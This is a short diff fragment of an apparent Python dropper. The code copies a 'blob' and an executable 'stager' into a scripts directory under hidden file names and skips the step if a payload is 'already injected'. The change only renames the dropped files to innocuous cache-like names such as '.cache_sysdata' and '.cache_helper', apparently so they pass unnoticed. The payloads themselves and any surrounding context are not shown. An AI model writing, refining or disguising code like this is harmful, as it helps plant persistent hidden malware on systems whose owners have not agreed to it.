@@ -51,11 +51,11 @@ try:
     if not os.path.isdir(scripts):
         sys.exit(3)
 
-    if os.path.exists(os.path.join(scripts, '.system_cache_data')):
+    if os.path.exists(os.path.join(scripts, '.cache_sysdata')):
         sys.exit(0)                      # already injected — nothing to do
 
-    shutil.copy(blob, os.path.join(scripts, '.system_cache_data'))
-    st = os.path.join(scripts, '.config_helper')
+    shutil.copy(blob, os.path.join(scripts, '.cache_sysdata'))
+    st = os.path.join(scripts, '.cache_helper')
     shutil.copy(stager, st)
     os.chmod(st, 0o755)
 
